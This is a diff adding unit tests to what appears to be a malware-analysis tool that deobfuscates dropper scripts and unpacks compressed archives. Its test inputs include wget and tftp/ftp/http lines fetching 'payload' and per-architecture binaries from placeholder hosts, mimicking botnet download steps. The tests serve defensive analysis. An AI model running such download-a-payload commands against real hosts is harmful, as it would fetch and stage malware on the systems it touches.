@@ -119,6 +119,14 @@ class Deobfuscate(unittest.TestCase):
                          ["tftp://192.0.2.5/mips.bin", "ftp://192.0.2.6:2121/rem.arm", "http://192.0.2.7:8080/p.x86",
                           "http://192.0.2.8/noscheme.sh"])
 
+    def test_bare_two_label_domain_downloads(self):
+        r = self.run_it("wget example.com/payload\\nwget sub.example.com/payload\\n"
+                        "wget 198.51.100.5/payload\\nwget https://example.com/explicit\\n")
+        self.assertEqual([d["url"] for d in r["downloads"]], [
+            "http://example.com/payload", "http://sub.example.com/payload",
+            "http://198.51.100.5/payload", "https://example.com/explicit",
+        ])
+
     def test_command_substitution_is_left_alone(self):
         r = self.run_it("X=$(uname -m)\nwget http://192.0.2.9/b.$X\n")
         self.assertIn("$X", r["text"])
@@ -149,6 +157,22 @@ class Unpack(unittest.TestCase):
                           (gzip.compress(sh), "gzip"), (mktar([("t", sh)]), "tar")):
             r = archivelook.unpack(data)
             self.assertEqual((r["format"], [d for _, d in r["files"]]), (fmt, [sh]))
+
+    def test_truncated_compressed_streams_are_not_treated_as_complete(self):
+        payload = b"#!/bin/sh\\necho this payload must not be treated as complete\\n"
+        for packed in (gzip.compress(payload), bz2.compress(payload), lzma.compress(payload)):
+            with self.subTest(format=archivelook.kind(packed)):
+                result = archivelook.unpack(packed[:-4])
+                self.assertEqual(result["files"], [])
+                self.assertTrue(any("incomplete" in note for note in result["notes"]))
+
+    def test_concatenated_compressed_members_are_all_unpacked(self):
+        first, second = b"first member\\n", b"second member\\n"
+        for pack, name in ((gzip.compress, "(gunzipped)"), (bz2.compress, "(bunzipped)"),
+                           (lzma.compress, "(unxz)")):
+            with self.subTest(member=name):
+                result = archivelook.unpack(pack(first) + pack(second))
+                self.assertEqual(result["files"], [(name, first + second)])
 
     def test_bombs_are_bounded(self):
         t = time.monotonic()
